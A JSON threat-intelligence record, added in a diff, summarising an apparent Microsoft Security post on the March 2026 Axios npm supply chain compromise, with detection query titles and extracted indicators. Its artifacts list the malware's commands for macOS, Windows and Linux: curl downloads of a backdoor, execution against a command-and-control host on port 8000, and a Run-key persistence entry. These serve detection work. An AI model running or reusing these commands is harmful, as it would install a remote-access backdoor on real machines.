@@ -1,0 +1,123 @@
+{
+ "id": "2026-04-01-microsoft-mitigating-the-axios-npm-supply-chain-compromise",
+ "source": "microsoft",
+ "sourceName": "Microsoft Security",
+ "title": "Mitigating the Axios npm supply chain compromise",
+ "url": "https://www.microsoft.com/en-us/security/blog/2026/04/01/mitigating-the-axios-npm-supply-chain-compromise/",
+ "published": "2026-04-01",
+ "summary": "On March 31, 2026, the popular HTTP client Axios experienced a supply chain attack, causing two newly published npm packages for version updates to download from command and control (C2) that Microsoft Threat Intelligence has attributed to the North Korean state actor Sapphire Sleet. Although the malicious versions are no longer available for download, since Axios is one of the most widely used HTTP clients in the JavaScript ecosystem, this compromise exposed hundreds to potentially millions of users.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "KQL",
+   "title": "Installed Node.js packages with malicious versions",
+   "tables": [
+    "DeviceTvmSoftwareInventory"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "Detect the RAT dropper and subsequent download and execution",
+   "tables": []
+  },
+  {
+   "language": "KQL",
+   "title": "Connection to known C2",
+   "tables": [
+    "DeviceNetworkEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "Curl execution to download the backdoor",
+   "tables": [
+    "DeviceProcessEvents"
+   ]
+  },
+  {
+   "language": "KQL",
+   "title": "IP list and domain list- _Im_NetworkSession",
+   "tables": []
+  },
+  {
+   "language": "KQL",
+   "title": "IP list - _Im_WebSession",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "nohup osascript … &",
+   "program": "nohup",
+   "truncated": true,
+   "section": "macOS (Darwin)"
+  },
+  {
+   "kind": "command",
+   "platform": "macos",
+   "raw": "sh -c 'curl -o /Library/Caches/com.apple.act.mond -d packages.npm.org/product0 -s",
+   "program": "sh",
+   "section": "macOS (Darwin)"
+  },
+  {
+   "kind": "command",
+   "platform": "macos",
+   "raw": "/bin/zsh -c \"/Library/Caches/com.apple.act.mond http://sfrclak.com:8000/6202033 &\" &>",
+   "program": "zsh",
+   "section": "macOS (Darwin)"
+  },
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\MicrosoftUpdate",
+   "section": "Windows"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c curl -s -X POST -d \"packages.npm.org/product1\"",
+   "program": "cmd.exe",
+   "section": "Windows"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\ProgramData\\wt.exe\" -w hidden -ep bypass -file",
+   "program": "wt.exe",
+   "section": "Windows"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/tmp/ld.py",
+   "section": "Linux/others"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "nohup python3 … &, suppressing output (> /dev/null 2>&1)",
+   "program": "nohup",
+   "truncated": true,
+   "section": "Linux/others"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "nohup python3 /tmp/ld.py http://sfrclak.com:8000/6202033 … &",
+   "program": "nohup",
+   "truncated": true,
+   "section": "Linux/others"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "/bin/sh -c \"curl -o /tmp/ld.py -d packages.npm.org/product2 -s",
+   "program": "sh",
+   "truncated": true,
+   "section": "Linux/others"
+  }
+ ]
+}
